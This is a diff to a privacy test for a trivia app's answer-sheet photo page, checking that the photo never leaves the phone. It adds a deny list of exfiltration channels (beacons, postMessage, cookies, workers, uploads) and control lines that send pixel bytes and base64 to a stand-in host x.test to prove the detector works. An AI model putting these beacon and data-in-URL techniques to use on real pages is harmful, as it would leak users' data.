@@ -15,6 +15,15 @@
       run of pixel numbers, not the file's name. Nothing else (XHR, beacon, socket, FormData) was ever touched, and the
       picked file's object URL was let go.
 
+   Added 18 Nov (main's review and review 1 of the tests): the other doors out of a page. The stand-in browser now also
+   records every Image or element src/href (other than the picked file's own blob: URL), HTML with a src in it, a style
+   url(), document.cookie, postMessage, window.open, a page move, form submit, a Worker, navigator.share and clipboard,
+   IndexedDB, the Cache API, a service worker and any Supabase storage, table, function or channel call; toDataURL and
+   toBlob sit on the canvas element as in a browser, so using them is seen in the run. Every value handed to anything
+   (the calls, storage, the address bar, each door above) is searched for the drawn photo's own bytes (as a list, as
+   base64, inside a data: URL); two controls prove the recorders and the photo finder see what they look for. The run
+   ends with a synchronous throw when any check failed (drainMicrotasks first), so jsc exits non-zero (3) on a failure.
+
    The Worker half (no route keeps an image it is sent) is tools/test-paper-photo-worker-no-image.js.
 
    Run: jsc tools/test-paper-photo-no-upload.js   (from the repo root) */
@@ -24,6 +33,10 @@ function show(n, c, extra) { ran++; print((c ? '  ok   ' : '  FAIL ') + n + (ext
 
 var MARK = 'venueplay/app/trivia/mark.html';
 var PHONE_FILES = [MARK, 'venueplay/app/vp-sheetread.js', 'venueplay/app/vp-papersheet.js', 'venueplay/app/vp-paperphoto.js'];
+/* vp-paperphoto.js is the bar computer's half (it loads scripts and opens the print window on purpose), so the extra doors
+   below are banned in the three files the marking phone runs with the picture in memory. vp-session.js is loaded by mark.html
+   for the host sign-in only; it is checked never to touch the page's picture at all. */
+var PHONE_PICTURE_FILES = [MARK, 'venueplay/app/vp-sheetread.js', 'venueplay/app/vp-papersheet.js'];
 
 print('\n1. the files the marking phone runs');
 var BANNED = [['XMLHttpRequest', /XMLHttpRequest/], ['sendBeacon', /sendBeacon/], ['FormData', /FormData/], ['WebSocket', /WebSocket/],
@@ -36,6 +49,16 @@ PHONE_FILES.forEach(function (f) {
 ['venueplay/app/vp-sheetread.js', 'venueplay/app/vp-papersheet.js', 'venueplay/app/vp-paperphoto.js'].forEach(function (f) {
   show(f + ': no fetch at all', !/\bfetch\s*\(/.test(readFile(f)));
 });
+var DOORS = [['import()', /\bimport\s*\(/], ['location.href, assign or replace', /location\s*\.\s*(href\s*=[^=]|assign|replace)/], ['window.open', /window\s*\.\s*open\s*\(/],
+  ['postMessage', /postMessage/], ['document.cookie', /cookie/], ['Supabase storage or an upload', /storage\s*\.\s*from\s*\(|\.upload\s*\(/], ['a service worker', /serviceWorker/],
+  ['OffscreenCanvas', /OffscreenCanvas|convertToBlob/], ['createImageBitmap', /createImageBitmap/], ['btoa', /\bbtoa\s*\(/],
+  ['a script, img, iframe, link, form, a, object or embed element', /createElement\s*\(\s*["'](script|img|iframe|link|form|a|object|embed|audio|video|source)["']/i],
+  ['a src, href or action set by setAttribute', /setAttribute\s*\(\s*["'](src|href|action|formaction|srcset|poster|ping)["']/i], ['a form submit', /\.(request)?[sS]ubmit\s*\(/],
+  ['a Worker', /\bnew\s+(Shared)?Worker\s*\(|importScripts/], ['the clipboard', /clipboard/], ['srcdoc or srcset', /srcdoc|srcset/], ['a .href set', /\.href\s*=[^=]/], ['document.write', /document\s*\.\s*write/]];
+PHONE_PICTURE_FILES.forEach(function (f) {
+  var src = readFile(f), hits = DOORS.filter(function (b) { return b[1].test(src); }).map(function (b) { return b[0]; });
+  show(f + ': no other door out (' + DOORS.map(function (b) { return b[0]; }).join(', ') + ')', hits.length === 0, hits.join(', '));
+});
 var markSrc = readFile(MARK);
 var fetches = markSrc.match(/\bfetch\s*\(/g) || [];
 show('mark.html: exactly one network call, and it posts JSON.stringify(body)', fetches.length === 1 &&
@@ -44,6 +67,11 @@ var srcs = (markSrc.match(/<script[^>]*\ssrc="[^"]*"/g) || []).map(function (s) 
 var WANT_SRCS = ['/app/vendor/supabase-js-2.118.0.min.js', '/app/vp-session.js', '/app/vendor/jsQR-1.4.0.min.js', '/app/vp-papersheet.js', '/app/vp-sheetread.js'];
 show('mark.html loads only its five known scripts (nothing new that could send a picture)', srcs.join('|') === WANT_SRCS.join('|'), srcs.join(', '));
 var sets = markSrc.match(/\.setItem\(/g) || [];
+var imgs = markSrc.match(/new\s+Image\s*\(/g) || [], srcSets = markSrc.match(/\.src\s*=[^=]/g) || [];
+show('mark.html makes one Image and sets one src, the picked file\'s own blob URL (no Image or src beacon)', imgs.length === 1 && srcSets.length === 1 &&
+  markSrc.indexOf('var img = new Image(), url = URL.createObjectURL(f);') >= 0 && markSrc.indexOf('    img.src = url;\n') >= 0, imgs.length + ' new Image, ' + srcSets.length + ' .src =');
+var sessSrc = readFile('venueplay/app/vp-session.js');
+show('vp-session.js (loaded by mark.html for the host sign-in) never touches the page\'s picture: no VPMark, ImageData, canvas or toDataURL', !/VPMark|ImageData|canvas|toDataURL|toBlob/.test(sessSrc));
 show('mark.html writes the phone\'s storage in one place only (the marking pass)', sets.length === 1 && /\(stay \? localStorage : sessionStorage\)\.setItem\(KEY, JSON\.stringify\(o\)\)/.test(markSrc), sets.length + ' setItem');
 
 /* ---- 2. the real page script, run in a stand-in browser ---- */
@@ -57,10 +85,57 @@ var CASE = SIM.makeCase('clean', 0, { design: 3, mark: 'fill' });
 // the drawn photo as a phone's canvas hands it over: RGBA bytes, 0..255 (the sim draws one grey channel)
 var PHOTO = (function (g) { var d = new Uint8ClampedArray(g.w * g.h * 4); for (var i = 0; i < g.w * g.h; i++) { d[4 * i] = d[4 * i + 1] = d[4 * i + 2] = g.gray[i]; d[4 * i + 3] = 255; } return { w: g.w, h: g.h, data: d }; })(CASE.img);
 var FILE_NAME = 'IMG_4471-sheet-photo.jpg';
+var FINISHED = false;
+/* the photo's own fingerprint: a stretch of it with real detail in it (not blank paper), as the bytes a page could send */
+function b64(a) { var T = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/', s = '';
+  for (var i = 0; i < a.length; i += 3) { var n = (a[i] << 16) | ((a[i + 1] || 0) << 8) | (a[i + 2] || 0);
+    s += T[(n >> 18) & 63] + T[(n >> 12) & 63] + (i + 1 < a.length ? T[(n >> 6) & 63] : '=') + (i + 2 < a.length ? T[n & 63] : '='); } return s; }
+var FP = (function () {
+  for (var at = 0; at + 400 < PHOTO.data.length; at += 4 * 97) {
+    var d = {}, n = 0; for (var i = at; i < at + 96; i++) if (!d[PHOTO.data[i]]) { d[PHOTO.data[i]] = 1; n++; }
+    if (n >= 8) break;
+  }
+  var bytes = Array.prototype.slice.call(PHOTO.data, at, at + 300), keys = [bytes.slice(0, 24).join(','), bytes.slice(1, 25).join(','), bytes.slice(2, 26).join(',')];
+  for (var k = 0; k < 3; k++) keys.push(b64(bytes.slice(k, k + 90)).slice(8, 40));   // base64 at each of the three byte alignments
+  var obj = []; for (var j = at; j < at + 12; j++) obj.push('"' + j + '":' + PHOTO.data[j]); keys.push(obj.join(','));
+  return { at: at, keys: keys };
+})();
+/* where the photo is in a list of texts: its own bytes or base64 (also URL-escaped), a data: URL, a long base64 run, a long run
+   of numbers, a typed array written out as an object, or anything over 2000 characters */
+function photoIn(list) {
+  var why = [];
+  list.forEach(function (t) {
+    t = String(t); var u = t; try { u = decodeURIComponent(t); } catch (e) {}
+    [t, u].forEach(function (s, w) {
+      FP.keys.forEach(function (k, i) { if (s.indexOf(k) >= 0) why.push('the photo\'s own bytes (' + (i < 3 ? 'a list' : i < 6 ? 'base64' : 'an object') + ') in ' + t.slice(0, 50)); });
+      if (/data:/i.test(s)) why.push('a data: URL in ' + t.slice(0, 50));
+      if (/[A-Za-z0-9+\/]{120,}/.test(s)) why.push('base64 in ' + t.slice(0, 50));
+      if (/(\d{1,3}\s*,\s*){64,}/.test(s)) why.push('a run of pixel numbers in ' + t.slice(0, 50));
+      if (/("\d+"\s*:\s*\d{1,3}\s*,\s*){32,}/.test(s)) why.push('a typed array written out in ' + t.slice(0, 50));
+    });
+    if (t.length > 2000) why.push(t.length + ' characters in ' + t.slice(0, 50));
+  });
+  return why;
+}
 
 // what the stand-in browser saw
 var NET = [], OTHER = [], STORE = {}, URLS = { made: [], freed: [] }, TIMERS = [];
 function note(what) { OTHER.push(what); }
+/* every other door out of a page: OUT holds what went through one (any use is a failure); VALS holds every value the page handed
+   to anything (calls, storage, address bar, doors), searched afterwards for the photo itself */
+var OUT = [], VALS = [], PAGEURLS = [];
+function asText(v) { try { return typeof v === 'string' ? v : (JSON.stringify(v) || String(v)); } catch (e) { return String(v); } }
+function out(how, v) { OUT.push(how); VALS.push(how + ': ' + asText(v)); }
+function made(u) { return URLS.made.some(function (m) { return m.url === u; }); }
+function Worker(u) { out('a Worker', u); this.postMessage = function (m) { out('Worker.postMessage', m); }; }
+var SharedWorker = Worker;
+function OffscreenCanvas() { out('OffscreenCanvas', ''); }
+function createImageBitmap(x) { out('createImageBitmap', x); return Promise.resolve({}); }
+function postMessage(m) { out('postMessage', m); }
+var parent = window, top = window, opener = null;
+function open(u) { out('window.open', u); return null; }
+var indexedDB = { open: function (n) { out('IndexedDB', n); return {}; } };
+var caches = { open: function (n) { out('the Cache API', n); return Promise.resolve({ put: function (k, v) { out('Cache.put', k); } }); } };
 function XMLHttpRequest() { note('XMLHttpRequest'); this.open = function () {}; this.send = function () { note('XMLHttpRequest.send'); }; this.setRequestHeader = function () {}; }
 function WebSocket() { note('WebSocket'); this.send = function () { note('WebSocket.send'); }; }
 function EventSource() { note('EventSource'); }
@@ -75,11 +150,15 @@ function setTimeout(f) { TIMERS.push(f); return TIMERS.length; }
 function clearTimeout() {}
 function requestAnimationFrame() { return 0; }
 function cancelAnimationFrame() {}
-var location = { search: '?s=' + SID + '&h=ONEUSECODE', pathname: '/app/trivia/mark.html' };
-var history = { replaceState: function () {} };
-function storage(name) { return { getItem: function (k) { return (name + k) in STORE ? STORE[name + k] : null; }, setItem: function (k, v) { STORE[name + k] = String(v); }, removeItem: function (k) { delete STORE[name + k]; } }; }
+var location = { search: '?s=' + SID + '&h=ONEUSECODE', pathname: '/app/trivia/mark.html',
+  assign: function (u) { out('a page move', u); }, replace: function (u) { out('a page move', u); }, reload: function () {} };
+Object.defineProperty(location, 'href', { get: function () { return 'https://venueplay.com.au' + this.pathname + this.search; }, set: function (u) { out('a page move', u); } });
+var history = { replaceState: function (s, t, u) { PAGEURLS.push(String(u)); VALS.push('address bar: ' + asText(u) + asText(s)); }, pushState: function (s, t, u) { out('history.pushState', String(u) + asText(s)); } };
+function storage(name) { return { getItem: function (k) { return (name + k) in STORE ? STORE[name + k] : null; }, setItem: function (k, v) { STORE[name + k] = String(v); VALS.push(name + k + ': ' + String(v)); }, removeItem: function (k) { delete STORE[name + k]; } }; }
 var localStorage = storage('local:'), sessionStorage = storage('session:');
-var navigator = { userAgent: 'jsc', sendBeacon: function () { note('sendBeacon'); return true; }, mediaDevices: undefined };
+var navigator = { userAgent: 'jsc', sendBeacon: function (u, d) { note('sendBeacon'); VALS.push('beacon: ' + asText(u) + asText(d)); return true; }, mediaDevices: undefined,
+  share: function (d) { out('navigator.share', d); return Promise.resolve(); }, clipboard: { writeText: function (t) { out('the clipboard', t); return Promise.resolve(); }, write: function (t) { out('the clipboard', t); return Promise.resolve(); } },
+  serviceWorker: { register: function (u) { out('a service worker', u); return Promise.resolve({}); } } };
 
 /* A canvas: drawing a picture onto it and reading it back gives that picture's pixels, so "Take a photo instead" reads the
    drawn sheet the way a phone would. */
@@ -88,7 +167,7 @@ Ctx.prototype.drawImage = function (src) { if (src && src.__px) this.cv.__px = s
 Ctx.prototype.getImageData = function (x, y, w, h) { var p = this.cv.__px || { w: w, h: h, data: new Uint8ClampedArray(w * h * 4) }; return { width: p.w, height: p.h, data: p.data }; };
 Ctx.prototype.putImageData = function (d) { this.cv.__fromCanvas = { w: d.width, h: d.height, data: d.data }; };
 ['clearRect', 'fillRect', 'save', 'restore', 'translate', 'rotate', 'beginPath', 'moveTo', 'lineTo', 'closePath', 'stroke'].forEach(function (k) { Ctx.prototype[k] = function () {}; });
-Ctx.prototype.toDataURL = function () { note('toDataURL'); return 'data:image/png;base64,AAAA'; };
+Ctx.prototype.toDataURL = function () { note('toDataURL'); return 'data:image/png;base64,AAAA'; };   // not where a browser has it; kept in case
 function El(tag, id) {
   this.tagName = String(tag || 'div').toUpperCase(); this.id = id || ''; this.textContent = ''; this.innerHTML = ''; this.value = ''; this.disabled = false; this.hidden = false;
   this.checked = false; this.style = {}; this.children = []; this.h = {}; this.attrs = {}; this.clientWidth = 360; this.clientHeight = 640; this.width = 0; this.height = 0;
@@ -98,27 +177,49 @@ El.prototype.addEventListener = function (t, f) { (this.h[t] = this.h[t] || []).
 El.prototype.fire = function (t, ev) { var self = this; (this.h[t] || []).forEach(function (f) { f.call(self, ev || { target: self }); }); };
 El.prototype.click = function () { this.fire('click'); };
 El.prototype.appendChild = function (c) { this.children.push(c); return c; };
-El.prototype.setAttribute = function (k, v) { this.attrs[k] = String(v); };
+El.prototype.setAttribute = function (k, v) { this.attrs[k] = String(v); if (/^(src|href|action|formaction|srcdoc|srcset|poster|data|ping|style)$/i.test(k) && (k.toLowerCase() !== 'style' || /url\s*\(/i.test(String(v))) && !made(String(v))) out(this.tagName.toLowerCase() + ' ' + k, v); };
 El.prototype.getAttribute = function (k) { return k in this.attrs ? this.attrs[k] : null; };
 El.prototype.closest = function () { return this; };
 El.prototype.getContext = function () { return this.__ctx || (this.__ctx = new Ctx(this)); };
+// toDataURL and toBlob live on the canvas ELEMENT in a browser, so that is where the stand-in has them (review 1, 18 Nov)
+El.prototype.toDataURL = function () { note('toDataURL'); return 'data:image/png;base64,AAAA'; };
+El.prototype.toBlob = function (cb) { note('toBlob'); if (cb) Promise.resolve().then(function () { cb({}); }); };
+El.prototype.submit = El.prototype.requestSubmit = function () { out('a form submit', this.attrs); };
+El.prototype.insertAdjacentHTML = function (w, h) { if (/\b(src|href|srcset|action|poster|data|ping)\s*=|url\s*\(/i.test(h)) out('HTML with a src', h); };
+['src', 'href', 'action', 'srcdoc', 'srcset', 'poster', 'data', 'ping', 'formAction'].forEach(function (k) {
+  Object.defineProperty(El.prototype, k, { get: function () { return (this.__u && this.__u[k]) || ''; }, set: function (v) {
+    (this.__u = this.__u || {})[k] = v; if (!made(v)) out(this.tagName.toLowerCase() + '.' + k, v); } });
+});
+Object.defineProperty(El.prototype, 'innerHTML', { get: function () { return this.__html || ''; }, set: function (v) {
+  this.__html = String(v); if (/\b(src|href|srcset|action|poster|data|ping)\s*=|url\s*\(/i.test(this.__html)) out('HTML with a src', v); } });
+Object.defineProperty(El.prototype, 'style', { get: function () {
+  if (!this.__style) this.__style = new Proxy({}, { set: function (o, k, v) { o[k] = v; if (/url\s*\(/i.test(String(v))) out('a style url()', v); return true; } });
+  return this.__style; }, set: function () {} });
 El.prototype.play = function () { return Promise.resolve(); };
 var ELS = {};
 var document = {
   getElementById: function (id) { return ELS[id] || (ELS[id] = new El('div', id)); },
   createElement: function (t) { return new El(t); },
   querySelectorAll: function () { return []; },
-  head: new El('head'), body: new El('body')
+  head: new El('head'), body: new El('body'),
+  write: function (h) { out('document.write', h); }, writeln: function (h) { out('document.write', h); }
 };
+Object.defineProperty(document, 'cookie', { get: function () { return ''; }, set: function (v) { out('document.cookie', v); } });
 /* A picked file: the browser opens it as a picture, then the page draws it on a canvas. */
 function Image() { this.naturalWidth = 0; this.naturalHeight = 0; }
 Object.defineProperty(Image.prototype, 'src', { set: function (u) {
   var it = URLS.made.filter(function (m) { return m.url === u; })[0], me = this;
+  if (!it) out('Image.src', u);   // an Image pointed anywhere but the picked file's own blob: URL is a GET that leaves the phone
   if (!it || !it.file.__px) { Promise.resolve().then(function () { me.onerror && me.onerror(); }); return; }
   me.__px = it.file.__px; me.naturalWidth = it.file.__px.w; me.naturalHeight = it.file.__px.h;
   Promise.resolve().then(function () { me.onload && me.onload(); });
 } });
-var supabase = { createClient: function () { return { auth: { getSession: function () { return Promise.resolve({ data: { session: null } }); } } }; } };
+function sbDoor(what) { return function (a) { out('Supabase ' + what, a); var me = { upload: function (p, d) { out('Supabase storage upload', [p, d]); return Promise.resolve({}); },
+  insert: function (r) { out('Supabase insert', r); return Promise.resolve({}); }, upsert: function (r) { out('Supabase upsert', r); return Promise.resolve({}); },
+  update: function (r) { out('Supabase update', r); return Promise.resolve({}); }, send: function (m) { out('Supabase channel send', m); return Promise.resolve({}); },
+  subscribe: function () { return me; }, on: function () { return me; }, select: function () { return Promise.resolve({ data: [] }); } }; return me; }; }
+var supabase = { createClient: function () { return { auth: { getSession: function () { return Promise.resolve({ data: { session: null } }); } },
+  storage: { from: sbDoor('storage') }, from: sbDoor('table'), rpc: sbDoor('rpc'), channel: sbDoor('channel'), functions: { invoke: sbDoor('function') } }; } };
 
 /* The Worker, as far as the phone is concerned: answers by address, and records exactly what it was sent. */
 var markCalls = 0;
@@ -126,6 +227,7 @@ function reply(o, status) { return Promise.resolve({ status: status || 200, json
 function fetch(url, opts) {
   opts = opts || {};
   NET.push({ url: String(url), method: opts.method || 'GET', headers: opts.headers || {}, body: opts.body, bodyType: typeof opts.body });
+  VALS.push('fetch ' + String(url) + ' ' + asText(opts.headers) + ' ' + asText(opts.body));
   var path = String(url).replace(/^https:\/\/game\.venueplay\.com\.au/, '');
   if (path === '/paper/phone') return reply({ token: 'phone-pass', exp: 4102444800, venue: 'The Mini Bar', host: 'Sam' });
   if (path === '/host/paper/now') return reply({ state: 'photos', round: 1, rounds: 4, game_id: GAME, 'in': 0, of: 1, teams: [] });
@@ -219,6 +321,34 @@ async function settled() { for (var i = 0; i < 6; i++) await settle(); }
   show('the phone\'s storage holds the marking pass only (token, expiry, venue, host): no picture, no marks', keptOk && Object.keys(kept).sort().join() === 'exp,host,token,venue' &&
     STORE[keys[0]].length < 300, keys.join(', '));
 
+
+  print('\nthe other doors out of the page');
+  show('no picture by another door: no Image or element src/href but the picked file\'s blob URL, no HTML or style with a src, cookie, postMessage, window.open, page move, form submit, Worker, share, clipboard, IndexedDB, Cache, service worker or Supabase storage, table, function or channel call',
+    OUT.length === 0, OUT.join(', '));
+  var leaks = photoIn(VALS);
+  show('every value the page handed to anything (calls, storage, address bar, any door) carries none of the photo: not its bytes, as a list, as base64, or in a data: URL; nothing over 2000 characters',
+    VALS.length >= 8 && leaks.length === 0, leaks.slice(0, 3).join('; ') + ' (' + VALS.length + ' values)');
+
+  print('\nthe look itself sees what it looks for (controls)');
+  var o0 = OUT.length;
+  (0, eval)('new Image().src = "https://game.venueplay.com.au/p.gif?d=1"; var sc = document.createElement("script"); sc.src = "https://x.test/a.js?d=1";' +
+    'document.cookie = "px=1"; try { parent.postMessage({ px: [1, 2] }, "*"); } catch (e) {} document.getElementById("waitList").innerHTML = "<img src=\'https://x.test/p.gif\'>";' +
+    'location.href = "https://x.test/"; window.open("https://x.test/"); document.createElement("canvas").toDataURL("image/jpeg");');
+  var seen = OUT.slice(o0).join('|');
+  show('the recorders catch an Image beacon, a script src, a cookie, a postMessage, an <img> in HTML, a page move, window.open and a canvas toDataURL',
+    seen === 'Image.src|script.src|document.cookie|postMessage|HTML with a src|a page move|window.open' && OTHER[OTHER.length - 1] === 'toDataURL', seen + ' / ' + OTHER.join(','));
+  OTHER.pop();
+  var slice = Array.prototype.slice.call(PHOTO.data, FP.at, FP.at + 300);
+  var tries = [slice.join(','), JSON.stringify(PHOTO.data).slice(0, 4000), 'data:image/png;base64,' + b64(slice.slice(1)), 'https://x.test/p?d=' + encodeURIComponent(b64(slice.slice(2))),
+    'x' + b64(slice) + 'y', 'https://x.test/p.gif?d=' + slice.slice(0, 24).join(','), 'https://x.test/p.gif?d=' + b64(slice.slice(0, 30))];   // the last two are too short for the general rules: only the photo's own bytes find them
+  var found = tries.map(function (t) { return photoIn([t]).length > 0; });
+  show('the photo finder finds the drawn photo as a list of bytes, as a JSON object, in a data: URL, as escaped base64 in an address, as bare base64, and as a short list or short base64 in an address that only its own bytes give away', found.every(Boolean), found.join(','));
+
   if (bad) { print('\n' + bad + ' FAILED of ' + ran); throw new Error('paper photo no upload: ' + bad + ' failed'); }
+  FINISHED = true;
   print('\nALL ' + ran + ' CHECKS PASSED');
 })().catch(function (e) { print('ERROR ' + (e && e.stack || e)); bad++; throw e; });
+/* jsc exits 0 on a rejected promise, so: run every microtask now (the stand-in has no real timers), then throw here, at the
+   top level, when anything failed or the run never got to its end. jsc then exits 3. */
+if (typeof drainMicrotasks === 'function') drainMicrotasks();
+if (bad || !FINISHED) throw new Error('paper photo no upload: FAILED (' + bad + ' failed' + (FINISHED ? '' : ', the run never finished') + ')');
